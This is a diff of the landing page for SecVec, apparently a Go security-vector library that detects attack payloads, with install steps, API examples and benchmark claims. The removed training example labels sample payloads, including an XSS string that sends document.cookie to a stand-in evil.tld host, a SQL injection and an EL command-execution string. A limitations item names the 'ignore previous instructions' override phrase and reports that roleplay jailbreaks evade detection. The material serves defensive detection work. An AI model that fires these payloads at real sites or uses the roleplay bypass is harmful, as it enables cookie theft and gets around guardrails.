+        <h2 data-i18n="s6.h2">Non-Blocking Architectural Role &amp; Honest Remaining Boundaries</h2>
+        <p class="section-lead" data-i18n="s6.p">
+          Credible security systems state clearly what they are designed to do — and where statistical single-packet boundaries lie.
+        </p>
+      </div>
+
+      <ul class="boundary-list">
+        <li>
+          <span class="boundary-key key-pass" data-i18n="b1.k">Non-Blocking Triage Role</span>
+          <span data-i18n="b1.v"><strong>SecVec is engineered as a non-blocking continuous risk-scoring, alert-enrichment, byte-offset localization, anti-DDoS IP profiling, and unsupervised clustering engine</strong> — not a standalone single-boolean inline blocker. Consume <code>TriageTier()</code> (<code>T4_Critical</code> / <code>T3_High</code>), <code>ParamHits</code>, and <code>EdgeGuard</code> session windows alongside exact grammar parsers or WAF rules when enforcing hard blocks.</span>
+        </li>
+        <li>
+          <span class="boundary-key key-pass" data-i18n="b2.k">v0.2.4 Gates Verified</span>
+          <span data-i18n="b2.v"><strong>0.00%</strong> zero-overlap holdout FPR across all 8 models (61 classes, <code>287.7 KB</code> total); <strong>0.38%</strong> unseen <code>wild_holdout</code> benign FPR (<code>7 / 1,845</code>); <strong>40/40</strong> admin regex/WAF rules + <strong>30/30</strong> ops configs/logs clean with <strong>0 CWE pollution</strong>; <strong>32/32 (100%)</strong> wrapper anti-smuggling caught; <strong>92.69%</strong> wild threat recall; <strong>97.00%</strong> 5–48KB needle byte localization; <strong>0 B/op</strong> hot path at <strong>1.35M QPS</strong> (16c) and <strong>21.85 Gbps</strong> (20c).</span>
+        </li>
+        <li>
+          <span class="boundary-key key-lim" data-i18n="b3.k">Bare Short Fuzz Words (7.31% FNR)</span>
+          <span data-i18n="b3.v">Single-packet recall on bare <code>&le;7B</code> SecLists fuzz tokens (<code>"like"</code>, <code>"%g%g%g"</code>), unprefixed JDK class strings (<code>java.lang.Object</code>, Deserialization 68.4%), or delimiter-free PHP function names is intentionally conservative to preserve <code>&lt;0.5%</code> benign FPR. Multi-packet fuzzing bursts are caught at the session layer by <code>EdgeGuard</code> and <code>256d WireHighFreqFuzzer</code>.</span>
+        </li>
+        <li>
+          <span class="boundary-key key-lim" data-i18n="b4.k">Pure Prose Prompt Roleplay</span>
+          <span data-i18n="b4.v"><code>AtkPromptInjection</code> catches explicit override/jailbreak anchors (<code>ignore previous instructions</code>, system-prompt extraction, delimiter escapes), but pure literary story/persona roleplay without imperative override syntax achieves <strong>44.83%</strong> (13/29) in statistical vector space and requires semantic LLM guardrails when strict policy enforcement is needed.</span>
+        </li>
+        <li>
+          <span class="boundary-key key-lim" data-i18n="b5.k">Static C99 CGO Build</span>
+          <span data-i18n="b5.v">To unlock C99 16-bucket Fat Teddy NEON/SSSE3 SIMD and Glushkov MVS bit-parallel automata via <code>github.com/yaklang/minirehs</code>, SecVec compiles with <code>CGO_ENABLED=1</code> (default in Go). All C99 sources are self-contained inside the module with zero external system shared-library dependencies (no <code>libhs</code> / <code>libpcre2</code> host install required).</span>
+        </li>
+      </ul>
+    </section>
+
+    <!-- §7 Installation & Trainable Go API Workbench -->
+    <section class="paper-section" id="usage">
+      <div class="section-header">
+        <div class="section-kicker" data-i18n="s7.k">Section 7 · Getting Started &amp; Extensibility</div>
+        <h2 data-i18n="s7.h2">Install &amp; Embed Trainable, Incremental, and Clustering Go APIs</h2>
+        <p class="section-lead" data-i18n="s7.p">
+          Zero external ML runtimes, zero host dynamic libraries. Train from scratch on CPU in ~25s, absorb new 0-day or tenant-whitelist classes online in <strong>&lt;1 ms</strong>, crop 128d→64d models without retraining, or cluster unknown traffic and promote clusters into production models.
+        </p>
+      </div>
+
+      <div class="workbench" data-tab-group="install">
+        <div class="wb-tabs" role="tablist" aria-label="Install and build">
+          <button class="wb-tab" role="tab" aria-selected="true" data-tab="mod" data-i18n="inst.t1">Go Module</button>
+          <button class="wb-tab" role="tab" aria-selected="false" data-tab="bench" data-i18n="inst.t2">Run Quality &amp; Scaling Gates</button>
+          <button class="wb-tab" role="tab" aria-selected="false" data-tab="gen" data-i18n="inst.t3">Retrain 5 .svmodel Artifacts</button>
+        </div>
+
+        <div class="wb-panel" role="tabpanel" data-panel="mod">
+          <p class="wb-lead" data-i18n="inst.p1">Add <code>secvec</code> to your Go 1.22+ project (<code>CGO_ENABLED=1</code> default; embeds self-contained C99 <code>minirehs</code> SIMD/MVS automata &amp; 287.7 KB pre-trained models):</p>
+          <div class="cmd-box">
+            <span class="cmd-prompt" aria-hidden="true">$</span>
+            <code id="cmd-mod">go get github.com/yaklang/secvec@latest</code>
+            <button class="copy-btn" data-copy-target="#cmd-mod">Copy</button>
+          </div>
+          <p class="wb-foot" data-i18n="inst.f1">Supports <code>darwin/arm64</code>, <code>darwin/amd64</code>, <code>linux/amd64</code>, <code>linux/arm64</code>, and <code>windows/amd64</code> with zero host library installs.</p>
+        </div>
+
+        <div class="wb-panel" role="tabpanel" data-panel="bench" hidden>
+          <p class="wb-lead" data-i18n="inst.p2">Run the holdout quality gates, anti-smuggling suite, and <code>1 → 20</code> core zero-allocation throughput benchmarks locally:</p>
+          <div class="cmd-box">
+            <span class="cmd-prompt" aria-hidden="true">$</span>
+            <code id="cmd-bench">CGO_ENABLED=1 go test -v -run 'Test(HoldoutBenchmarkQualityGates|BenignRegexAndTextBlock)' . &amp;&amp; go test -bench='Benchmark(Short512|Streaming64K|EdgeGuard)' -benchmem -cpu=1,4,16 .</code>
+            <button class="copy-btn" data-copy-target="#cmd-bench">Copy</button>
+          </div>
+          <p class="wb-foot" data-i18n="inst.f2">Audit unseen real-world corpora with <code>go run ./examples/04_wild_github_audit -split=wild_holdout</code>.</p>
+        </div>
+
+        <div class="wb-panel" role="tabpanel" data-panel="gen" hidden>
+          <p class="wb-lead" data-i18n="inst.p3">Deterministically regenerate all 5 full-stack <code>assets/*.svmodel</code> binaries (~287.7 KB total) on pure Go CPU in ~9–25 seconds:</p>
+          <div class="cmd-box">
+            <span class="cmd-prompt" aria-hidden="true">$</span>
+            <code id="cmd-gen">CGO_ENABLED=1 go run ./cmd/secvec-gen -out ./assets</code>
+            <button class="copy-btn" data-copy-target="#cmd-gen">Copy</button>
+          </div>
+          <p class="wb-foot" data-i18n="inst.f3">Uses Matryoshka shared-prefix regularization, Hard-Negative Focal Loss, Fisher variance weighting, and temperature calibration.</p>
+        </div>
+      </div>
+
+      <div class="workbench" data-tab-group="examples">
+        <div class="wb-tabs" role="tablist" aria-label="Go API recipes">
+          <button class="wb-tab" role="tab" aria-selected="true" data-tab="api-fast" data-i18n="ex.t1">Zero-Alloc Triage &amp; EdgeGuard</button>
+          <button class="wb-tab" role="tab" aria-selected="false" data-tab="api-train" data-i18n="ex.t2">Train · Downgrade · &lt;1ms Incremental</button>
+          <button class="wb-tab" role="tab" aria-selected="false" data-tab="api-cluster" data-i18n="ex.t3">Clustering &amp; Cascade Chain</button>
+          <button class="wb-tab" role="tab" aria-selected="false" data-tab="api-http" data-i18n="ex.t4">HTTP Flow &amp; 64KB Doc Localization</button>
+        </div>
+
+        <div class="wb-panel" role="tabpanel" data-panel="api-fast">
+          <div class="code-frame">
+            <div class="code-frame-bar">
+              <span>triage_edgeguard.go · 0 B/op hot path + 42.7 ns DDoS cutoff</span>
+              <button class="copy-btn" data-copy-target="#code-fast">Copy</button>
+            </div>
+<pre id="code-fast"><code><span class="syn-kw">import</span> <span class="syn-str">"github.com/yaklang/secvec"</span>
+
+pm, _ := secvec.<span class="syn-fn">DefaultPayloadModel</span>()
+eg, _ := secvec.<span class="syn-fn">NewEdgeGuard</span>(secvec.<span class="syn-fn">DefaultEdgeGuardConfig</span>()) <span class="syn-cm">// ~320 KB fixed set-associative RAM</span>
+
+<span class="syn-cm">// 1. Quarantined flooder IPs short-circuit in ~42.7 ns/op (0 B/op, 0 allocs/op)</span>
+dec := eg.<span class="syn-fn">InspectPayload</span>(clientIP, rawPayload)
+<span class="syn-kw">if</span> dec.FastShortCircuit {
+    <span class="syn-kw">return</span>
 }
-if dec.ShouldReport {
-    report := dec.BuildReport(time.Now()) // 懒加载生成含 ATT&amp;CK 与 Top-3 异常段偏移的上报卡
-    sendToControlPlane(report)
+<span class="syn-kw">if</span> dec.ShouldReport {
+    rep := dec.<span class="syn-fn">BuildReport</span>(time.<span class="syn-fn">Now</span>()) <span class="syn-cm">// cooldown-gated card on 64KB bomb or cross-CWE burst</span>
+    log.<span class="syn-fn">Printf</span>(<span class="syn-str">"[EdgeGuard] IP=%s Reason=%s CWE=%s Score=%.1f"</span>, rep.IP, rep.Reason, rep.PrimaryCWE, rep.WindowScore)
 }
 
-// 2. 单包零分配极速推理（0 B/op, 0 allocs/op）：直出 Label、CWE、校准可信度与 TriageTier
-v2 := secvec.EmbedPayload2x(rawPayload)
-fast := pm.PredictFast2x(v2)
-fmt.Println(fast.BriefCN())
+<span class="syn-cm">// 2. Zero-allocation 128d embedding + 27-class inference (~10.41 µs/op, 0 allocs/op)</span>
+v2 := secvec.<span class="syn-fn">EmbedPayload2x</span>(rawPayload)
+fast := pm.<span class="syn-fn">PredictFast2x</span>(v2)
 
-// 3. 仅对 T3_High / T4_Critical 高可信告警按需展开白盒 TopDrivers 与 MITRE ATT&amp;CK 处置建议
-if fast.TriageTier() &gt;= secvec.TierHigh {
-    full := pm.Predict2x(v2)
-    att := full.EnrichATTACK()
-    fmt.Println(full.ExplanationCN, att.TechniqueID, att.MitigationCN)
+<span class="syn-cm">// 3. Non-blocking 4-tier triage: lazily expand whitebox drivers &amp; ATT&amp;CK only on T3/T4</span>
+<span class="syn-kw">if</span> fast.<span class="syn-fn">TriageTier</span>() &gt;= secvec.TierHigh {
+    full := pm.<span class="syn-fn">Predict2x</span>(v2)
+    att := full.<span class="syn-fn">EnrichATTACK</span>()
+    fmt.<span class="syn-fn">Println</span>(full.<span class="syn-fn">BriefCN</span>(), <span class="syn-str">"|"</span>, att.TechniqueID, full.ExplanationCN)
 }</code></pre>
+          </div>
         </div>
-      </div>
 
-      <div class="tab-panel" role="tabpanel" data-panel-group="api" data-panel="api-train" hidden>
-        <div class="codeblock-wrap">
-          <button class="copy-btn" data-copy-target="#code-b">copy</button>
-<pre class="codeblock"><code id="code-b">// 1. 构建训练样本（对易混淆业务白名单设 IsHardNegative=true，自动获得 HardNegBoost 放大梯度）
-samples := []secvec.Sample{
-    secvec.NewPayloadSample2x(secvec.ClassSQLi, "1' UNION ALL SELECT null,@@version-- ", false),
-    secvec.NewPayloadSample2x(secvec.ClassXSS, "&lt;svg/onload=fetch('//evil.tld?c='+document.cookie)&gt;", false),
-    secvec.NewPayloadSample2x(secvec.ClassBenignRegexRule, `(?i)\b(?:union\s+all\s+select|pg_sleep\s*\()`, true),
-    secvec.NewPayloadSample2x(secvec.ClassBenignConfigLog, "[db]\nhost = 127.0.0.1\nselect_timeout = 5s\nport = 5432", true),
-}
+        <div class="wb-panel" role="tabpanel" data-panel="api-train" hidden>
+          <div class="code-frame">
+            <div class="code-frame-bar">
+              <span>train_incremental.go · Pure-Go CPU training, Matryoshka crop &amp; &lt;1ms hot-reload</span>
+              <button class="copy-btn" data-copy-target="#code-train">Copy</button>
+            </div>
+<pre id="code-train"><code><span class="syn-cm">// 1. Train a custom 128d Matryoshka model from scratch (Hard-Negative Focal Loss + Temp Scaling)</span>
+cfg := secvec.<span class="syn-fn">DefaultTrainConfig</span>(secvec.SpacePayload)
+cfg.InputDim = secvec.DimPVec2x <span class="syn-cm">// supports 64 / 128 / 256</span>
+model128, err := secvec.<span class="syn-fn">Train</span>(samples, cfg)
 
-// 2. 纯 Go CPU 训练 128d 多原型 + 套娃前缀正则 MLP（带自适应多分类 ProtoTemp 校准）
-cfg := secvec.DefaultTrainConfig(secvec.SpacePayload)
-cfg.InputDim = secvec.DimPVec2x
-cfg.HardNegBoost = 2.8
-cfg.MatryoshkaWeight = 0.30 // 联合约束 64d 前缀子空间可分性
-model128, err := secvec.Train(samples, cfg)
+<span class="syn-cm">// 2. Zero-retrain Matryoshka downgrade (128d -&gt; 64d edge gate) &amp; orthogonal upgrade (-&gt; 256d)</span>
+edge64, _ := model128.<span class="syn-fn">Downgrade</span>(secvec.DimPVec)   <span class="syn-cm">// retains 98.00% holdout accuracy!</span>
+ndr256, _ := model128.<span class="syn-fn">Upgrade</span>(secvec.DimPVec4x)
 
-// 3. 免重训动态裁剪出 64d 边缘初筛模型，或零填充升级为 256d 全栈模型继续学习传输层特征
-edge64, _ := model128.Downgrade(secvec.DimPVec)
-full256, _ := model128.Upgrade(secvec.DimPVec4x)</code></pre>
+<span class="syn-cm">// 3. Sub-millisecond (&lt;1 ms) online few-shot learning for new 0-day or custom business rules</span>
+_ = model128.<span class="syn-fn">LearnIncrementalSlice</span>(secvec.ClassMeta{
+    Name: <span class="syn-str">"AtkCustomZeroDay"</span>, NameCN: <span class="syn-str">"专属0day利用"</span>, CWE: <span class="syn-str">"CWE-94"</span>, IsAttack: <span class="syn-kw">true</span>,
+}, [][]<span class="syn-kw">float32</span>{v2SampleA[:], v2SampleB[:]}, <span class="syn-num">4</span>)
+
+<span class="syn-cm">// 4. Save gzip+SHA256 .svmodel v2 and atomically hot-swap across lock-free worker goroutines</span>
+_ = model128.<span class="syn-fn">SaveFile</span>(<span class="syn-str">"custom_payload.svmodel"</span>)
+reloaded, _ := secvec.<span class="syn-fn">LoadModel</span>(<span class="syn-str">"custom_payload.svmodel"</span>)
+activeModelPtr.<span class="syn-fn">Store</span>(reloaded)</code></pre>
+          </div>
         </div>
-      </div>
 
-      <div class="tab-panel" role="tabpanel" data-panel-group="api" data-panel="api-inc" hidden>
-        <div class="codeblock-wrap">
-          <button class="copy-btn" data-copy-target="#code-c">copy</button>
-<pre class="codeblock"><code id="code-c">// 捕获新型 0-day 或专有协议利用载荷：仅需 1~5 条样本，<1ms 免重训在线注入新 CWE 类别！
-zeroDayVec := secvec.EmbedPayload2xString("${custom_el:runtime.exec('id')}")
-err := model.LearnIncrementalSlice(secvec.ClassMeta{
-    Name:          "AtkCustomEL_0Day",
-    CNName:        "专有表达式引擎 0-Day 利用",
-    IsAttack:      true,
-    Severity:      4,
-    CWE:           "CWE-917",
-    AttackID:      "T1190",
-    AttackTactic:  "TA0001",
-    CNDescription: "针对专有网关表达式引擎的远程命令执行利用链",
-}, [][]float32{zeroDayVec[:]}, 2)
-
-// 导出紧凑 Gzip + SHA-256 完整性校验的 .svmodel v2（单模型仅 ~40-86 KB），边缘节点 atomic 无锁热切换
-_ = model.SaveFile("edge_hot.svmodel")
-reloaded, _ := secvec.LoadModel("edge_hot.svmodel")
-liveModelPtr.Store(reloaded)</code></pre>
-        </div>
-      </div>
-
-      <div class="tab-panel" role="tabpanel" data-panel-group="api" data-panel="api-cluster" hidden>
-        <div class="codeblock-wrap">
-          <button class="copy-btn" data-copy-target="#code-d">copy</button>
-<pre class="codeblock"><code id="code-d">// 对边缘上报的未知/灰区 128d 向量执行 Canopy + 球面 K-Means++ 无监督聚簇与白盒特征提取
-pm, _ := secvec.DefaultPayloadModel()
-ccfg := secvec.DefaultClusterConfig(secvec.SpacePayload)
-ccfg.InputDim = secvec.DimPVec2x
-ccfg.SimilarityThreshold = 0.80
-
-rep := secvec.ClusterAndTag2x(unlabeledVecs2x, pm, ccfg)
-for _, cl := range rep.Clusters {
-    fmt.Printf("Cluster#%d size=%d cohesion=%.2f novel=%v suggested=%s\n",
-        cl.ID, cl.Size, cl.Cohesion, cl.IsNovel, cl.SuggestedLabel)
-    if cl.IsNovel &amp;&amp; cl.Size &gt;= 5 {
-        // 经安全专家审核确认后，一键将该新簇转正为模型的一等公民分类标签：
-        _ = secvec.PromoteClusterSlices(pm, cl, rawSlices, secvec.ClassMeta{
-            Name: "AtkPrivateRPC_Frame", CNName: "私有 RPC 帧注入", IsAttack: true, Severity: 4, CWE: "CWE-94",
+        <div class="wb-panel" role="tabpanel" data-panel="api-cluster" hidden>
+          <div class="code-frame">
+            <div class="code-frame-bar">
+              <span>cluster_chain.go · Canopy + Spherical K-Means++ discovery &amp; CascadeFunnel</span>
+              <button class="copy-btn" data-copy-target="#code-cluster">Copy</button>
+            </div>
+<pre id="code-cluster"><code><span class="syn-cm">// 1. Unsupervised clustering of T1/T2 gray-zone vectors + one-call promotion into classifier</span>
+clusters := secvec.<span class="syn-fn">ClusterAndTag2x</span>(unknownVecs, pm, secvec.<span class="syn-fn">DefaultClusterConfig</span>())
+<span class="syn-kw">for</span> _, cl := <span class="syn-kw">range</span> clusters {
+    <span class="syn-kw">if</span> cl.SuggestedAction == <span class="syn-str">"new_family_candidate"</span> {
+        _ = secvec.<span class="syn-fn">PromoteCluster2x</span>(pm, cl, unknownVecs, secvec.ClassMeta{
+            Name: <span class="syn-str">"AtkCampaign_"</span> + fmt.<span class="syn-fn">Sprint</span>(cl.ID), CWE: <span class="syn-str">"CWE-693"</span>, IsAttack: <span class="syn-kw">true</span>,
         })
     }
+}
+
+<span class="syn-cm">// 2. Composable multi-resolution serial Chain (1.84 µs scalar gate -&gt; 64d -&gt; 128d)</span>
+chain := secvec.<span class="syn-fn">NewChain</span>(
+    secvec.PolicyCascade,
+    secvec.FastScalarGate{},
+    &amp;secvec.ModelStage{StageName: <span class="syn-str">"l1-64d"</span>, Model: edge64},
+    &amp;secvec.ModelStage{StageName: <span class="syn-str">"l2-128d"</span>, Model: pm},
+)
+res := chain.<span class="syn-fn">RunPayload2x</span>(rawPayload, v2)</code></pre>
+          </div>
+        </div>
+
+        <div class="wb-panel" role="tabpanel" data-panel="api-http" hidden>
+          <div class="code-frame">
+            <div class="code-frame-bar">
+              <span>http_and_longdoc.go · Bilateral HTTP attribution &amp; 64KB+ byte-span localization</span>
+              <button class="copy-btn" data-copy-target="#code-http">Copy</button>
+            </div>
+<pre id="code-http"><code>eng, _ := secvec.<span class="syn-fn">DefaultEngine</span>()
+
+<span class="syn-cm">// 1. Full-stack HTTP + L4 Wire analysis: pinpoints ParamHits + Request/Response/Traffic/Wire classes</span>
+full := eng.<span class="syn-fn">AnalyzeFullStack</span>(rawHTTPReq, rawHTTPResp, secvec.FlowMeta{StatusCode: <span class="syn-num">500</span>}, &amp;wireTelemetry)
+<span class="syn-kw">for</span> _, hit := <span class="syn-kw">range</span> full.HTTP.ParamHits {
+    fmt.<span class="syn-fn">Printf</span>(<span class="syn-str">"Param %s (%s) -&gt; %s (%s)\n"</span>, hit.Name, hit.Location, hit.Pred.Label, hit.Pred.CWE)
+}
+
+<span class="syn-cm">// 2. Zero-truncation 64KB+ document streaming with exact [ByteStart, ByteEnd) needle spans</span>
+doc := secvec.<span class="syn-fn">AnalyzeDocumentTopN</span>(largeBody, secvec.SensitivityCodeAndDocSafe, <span class="syn-num">3</span>)
+<span class="syn-kw">for</span> _, anom := <span class="syn-kw">range</span> doc.Anomalies {
+    fmt.<span class="syn-fn">Printf</span>(<span class="syn-str">"Span [%d:%d] Chain=%s Score=%.2f\n"</span>, anom.ByteStart, anom.ByteEnd, anom.DominantChain, anom.AttackScore)
+}</code></pre>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- §8 Reproducibility & BibTeX Citation -->
+    <section class="paper-section" id="reproduce">
+      <div class="section-header">
+        <div class="section-kicker" data-i18n="s8.k">Section 8 · Artifact Availability &amp; Citation</div>
+        <h2 data-i18n="s8.h2">Reproducibility Commands &amp; BibTeX Reference</h2>
+        <p class="section-lead" data-i18n="s8.p">
+          Every figure, false-positive rate, recall metric, and multi-core throughput curve on this page is generated directly from executable tests and benchmarks in the repository.
+        </p>
+      </div>
+
+      <div class="repro-grid">
+        <div class="code-frame">
+          <div class="code-frame-bar">
+            <span data-i18n="rep.bar">Reproduce All Quality Gates &amp; Scaling Benchmarks</span>
+            <button class="copy-btn" data-copy-target="#code-repro">Copy</button>
+          </div>
+<pre id="code-repro"><code><span class="syn-cm"># 1. Holdout FPR=0.00%, Matryoshka bit-identity, 256d doc sync &amp; 32/32 anti-smuggling</span>
+CGO_ENABLED=1 go test -count=1 ./...
+
+<span class="syn-cm"># 2. Unseen wild_holdout complex benign FPR (0.38%) &amp; 14-family recall (92.69%)</span>
+CGO_ENABLED=1 go run ./examples/04_wild_github_audit -split=wild_holdout
+
+<span class="syn-cm"># 3. 5KB-48KB long-document genre suppression &amp; 97.0% byte-span localization</span>
+CGO_ENABLED=1 go test -v -run TestLongDocumentGenreAndNeedleLocalization .
+
+<span class="syn-cm"># 4. Single-core &amp; 1-&gt;20 core zero-allocation scaling benchmarks</span>
+CGO_ENABLED=1 go test -bench=. -benchmem -cpu=1,2,4,8,16,20 -benchtime=500ms .</code></pre>
+        </div>
+
+        <div class="code-frame">
+          <div class="code-frame-bar">
+            <span>BibTeX · SecVec v0.2.4</span>
+            <button class="copy-btn" data-copy-target="#code-bibtex">Copy</button>
+          </div>
+<pre id="code-bibtex"><code>@software{yaklang_secvec_2026,
+  author       = {VillanCh and {Yaklang Contributors}},
+  title        = {{SecVec}: Wire-Speed Explainable Matryoshka
+                  Security Vectors, Non-Blocking Triage, and
+                  Trainable Anti-{DDoS} Engine},
+  year         = {2026},
+  version      = {v0.2.4},
+  license      = {MIT},
+  url          = {https://github.com/yaklang/secvec}
 }</code></pre>
         </div>
       </div>
-    </div>
+    </section>
 
-    <!-- Unified API Table -->
-    <div class="cmp-wrap">
-      <table class="cmp-table">
-        <thead>
-          <tr>
-            <th data-i18n="apith.1">扩展能力域</th>
-            <th data-i18n="apith.2">核心导出函数 / 方法</th>
-            <th data-i18n="apith.3">技术特性与适用场景</th>
-          </tr>
-        </thead>
-        <tbody>
-          <tr><td><strong>Matryoshka Embedding</strong></td><td class="mono">EmbedPayload / EmbedPayload2x / EmbedPayload4x</td><td data-i18n="apir.1">64d / 128d / 256d 严格前缀比特级恒等，支持 <code>SensitivityStrict / Balanced / CodeAndDocSafe</code></td></tr>
-          <tr><td><strong>Streaming Long-Doc</strong></td><td class="mono">AnalyzeDocument / AnalyzeDocumentTopN(raw, prof, topN)</td><td data-i18n="apir.2">单遍 L1d 流式扫描，返回体裁一致性、<code>HighDensityBomb</code> 与异常段 <code>[ByteStart, ByteEnd)</code></td></tr>
-          <tr><td><strong>Zero-Alloc Inference</strong></td><td class="mono">PredictFast2x(v2) / Predict2x(v2) / EnrichATTACK()</td><td data-i18n="apir.3"><code>0 allocs/op</code> 直出中文 CWE 与四级可信度 <code>TriageTier()</code>，按需懒加载 ATT&amp;CK 处置卡</td></tr>
-          <tr><td><strong>Full-Stack HTTP &amp; NDR</strong></td><td class="mono">eng.AnalyzeHTTP(...) / eng.AnalyzeFullStack(..., wire)</td><td data-i18n="apir.4">拆解 Query/Cookie/Header/JSON 参数位置 + 请求/响应/双向定性 + <code>Attacker.Role</code> 归因</td></tr>
-          <tr><td><strong>Edge Anti-DDoS Guard</strong></td><td class="mono">NewEdgeGuard(cfg) &rarr; eg.InspectPayload(ip, raw)</td><td data-i18n="apir.5">64 分片组相联固定内存，高密炸弹单次即封 + 跨 CWE 累计隔离 + <code>42.7 ns</code> 短路熔断</td></tr>
-          <tr><td><strong>Pure-Go Training</strong></td><td class="mono">secvec.Train(samples, cfg) / Downgrade / Upgrade</td><td data-i18n="apir.6">Fisher 层内加权 + 球面多原型 + Hard-Negative Focal Loss + 套娃前缀联合正则 + 温度校准</td></tr>
-          <tr><td><strong>Incremental &amp; Cluster</strong></td><td class="mono">LearnIncrementalSlice / ClusterAndTag2x / PromoteClusterSlices</td><td data-i18n="apir.7"><code>&lt;1 ms</code> 免重训吸收 0-day 或业务专属白名单；无监督发现未知流量簇并一键转正导出 <code>.svmodel</code></td></tr>
-        </tbody>
-      </table>
-    </div>
-  </div>
-</section>
+  </main>
+</div>
 
-</main>
-
+<!-- Editorial Footer -->
 <footer class="site-footer">
   <div class="foot-inner">
     <div class="foot-brand">
-      <span class="dim">© <span id="foot-year">2026</span> yaklang/secvec</span>
-      <span class="dim">·</span>
-      <span class="dim" data-i18n="foot.mit">MIT 许可</span>
-      <span class="dim">·</span>
-      <span class="dim">v0.2.4</span>
+      <svg width="20" height="20" aria-hidden="true"><use href="#secvec-seal"/></svg>
+      <span><strong>SecVec</strong> · © <span id="foot-year">2026</span> VillanCh / yaklang · <span data-i18n="foot.mit">MIT Licensed</span> · <span data-i18n="foot.engine">Powered by minirehs SIMD + MVS</span></span>
     </div>
     <div class="foot-links">
-      <a href="https://github.com/yaklang/secvec" target="_blank" rel="noopener">GitHub</a>
-      <a href="https://github.com/yaklang/secvec/blob/main/README.md" target="_blank" rel="noopener">README</a>
-      <a href="https://github.com/yaklang/secvec/blob/main/docs/DIMENSIONS.md" target="_blank" rel="noopener" data-i18n="foot.dims">256d 白皮书</a>
-      <a href="https://github.com/yaklang/secvec/blob/main/docs/TRAINING_FP_FN_ANALYSIS.md" target="_blank" rel="noopener" data-i18n="foot.fpfn">FP/FN 报告</a>
-      <a href="https://github.com/yaklang/minirehs" target="_blank" rel="noopener">minirehs _&gt;</a>
-      <a href="https://yaklang.io/javajive/" target="_blank" rel="noopener">JavaJive _&gt;</a>
-      <a href="https://github.com/yaklang/yaklang" target="_blank" rel="noopener">yaklang _&gt;</a>
+      <a href="https://github.com/yaklang/secvec" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://github.com/yaklang/secvec/blob/main/README.md" target="_blank" rel="noopener noreferrer">README</a>
+      <a href="https://github.com/yaklang/secvec/blob/main/docs/DIMENSIONS.md" target="_blank" rel="noopener noreferrer" data-i18n="foot.dims">256d Whitepaper</a>
+      <a href="https://github.com/yaklang/secvec/blob/main/docs/TRAINING_FP_FN_ANALYSIS.md" target="_blank" rel="noopener noreferrer" data-i18n="foot.fpfn">FP/FN Audit</a>
+      <a href="https://github.com/yaklang/secvec/tree/main/examples" target="_blank" rel="noopener noreferrer" data-i18n="foot.ex">Examples</a>
+      <a href="https://pkg.go.dev/github.com/yaklang/secvec" target="_blank" rel="noopener noreferrer">pkg.go.dev</a>
+      <a href="https://github.com/yaklang/minirehs" target="_blank" rel="noopener noreferrer">minirehs ↗</a>
+      <a href="https://yaklang.io/javajive/" target="_blank" rel="noopener noreferrer">JavaJive ↗</a>
     </div>
   </div>
 </footer>
 
 <div class="toast" id="toast" role="status" aria-live="polite"></div>
+<div class="chart-tooltip" id="chart-tooltip" aria-hidden="true"></div>
 
+<!-- Bilingual EN / 中文 i18n Controller -->
 <script>
-  (function () {
-    var LANG_KEY = "secvec:lang";
-    var TITLE = {
-      zh: "secvec — 线速可解释安全套娃向量、风险分诊、防 DDoS 与可训练聚类引擎",
-      en: "secvec — Wire-Speed Explainable Matryoshka Security Vector & Anti-DDoS Triage Engine"
-    };
-    var I18N = {
-      zh: {},
-      en: {
-        "skip": "Skip to benchmarks",
-        "prov.1": "PVec(64) ⊂ PVec2x(128) ⊂ PVec4x(256)",
-        "prov.2": "Teddy SIMD + Glushkov MVS · No GPU / No ONNX",
-        "prov.3": "0 B/op · 0 allocs/op · 5 models in 287.7 KB",
-        "prov.4": "MIT licensed",
-        "nav.install": "install",
-        "nav.fpfn": "FP & FN",
-        "nav.scaling": "scaling",
-        "nav.why": "why so fast",
-        "nav.train": "trainable API",
-        "nav.dims": "256d Specs",
-        "nav.report": "FP/FN Audit",
-        "hero.b1": "C99 Fat Teddy SIMD + Glushkov MVS",
-        "hero.b2": "No GPU · No ONNX · No Python",
-        "hero.b3": "61 CWE & ATT&CK Prebuilt Classes",
-        "hero.b4": "0 B/op · 0 allocs/op Hot Path",
-        "hero.title": 'Wire-speed explainable security vectors.<span class="hero-title-dim">Non-blocking triage · Edge anti-DDoS · Pure-Go trainable clustering.</span>',
-        "hero.sub": 'Built on <a href="https://github.com/yaklang/minirehs" target="_blank" rel="noopener">yaklang/minirehs</a> compiled automata. Encodes arbitrary-length payloads, 64KB+ code/articles, HTTP bidirectional flows, and L4/TLS/session telemetry into bit-identical nested Matryoshka vectors — eliminating <code>1024B</code> truncation blind spots, hash-collision FPs, and algorithmic complexity bombs.',
-        "hero.cta1": "FP / FN Benchmarks",
-        "hero.cta2": "1 → 20 Core Scaling",
-        "hero.cta3": "Trainable Go APIs",
-        "hero.m1": "11,033 wild GitHub/CRS/CVE benchmark records",
-        "hero.m2": "CGO -race zero-regression CI gates",
-        "hero.m3": "<1 ms pure-Go online incremental learning",
-        "stat.1": "<strong>Holdout / Unseen Wild Benign FPR</strong> — 0/240 FP on standard holdout; only 7/1,845 FP across real <code>.min.js</code>, code &amp; fenced security blogs",
-        "stat.2": "<strong>Unseen Wild Threat Recall</strong> — 1,584 / 1,709 real GitHub/CRS/CVE exploits detected (7.31% FNR; 100% JNDI/CRLF, 99.4% LFI, 95.7% XSS)",
-        "stat.3": "<strong>No-CWE Admin Rules &amp; Anti-Smuggling</strong> — 40 WAF regexes + 30 config/log blocks with 0 FP; 32/32 wrapper-smuggled exploits caught",
-        "stat.4": "<strong>16-Core Zero-Alloc End-to-End QPS</strong> — <code>10.41 µs</code> single-core (<code>96K QPS/core</code>), <strong>14.11×</strong> lock-free scaling at <code>0 allocs/op</code>",
-        "stat.5": "<strong>64KB Streaming Line-Rate Bandwidth</strong> — 11.20 Gbps on clean <code>.min.js</code>; 21.85 Gbps with <code>Top-3</code> bomb bailout (36.9× faster)",
-        "stat.6": "<strong>EdgeGuard DDoS Short-Circuit</strong> — ~23.4M QPS/core zero-CGO cutoff in fixed ~320 KB 64-shard set-associative memory",
-        "inst.h2": "Install &amp; 1-Click Local Reproduction",
-        "inst.p": "Every accuracy, FPR, FNR, single-core latency, and multi-core throughput figure on this page is reproducible locally from the repository.",
-        "inst.t1": "1. Go Library",
-        "inst.t2": "2. Reproduce FP/FN Audit",
-        "inst.t3": "3. Multi-Core Scaling Bench",
-        "inst.t4": "4. Retrain All 5 Models",
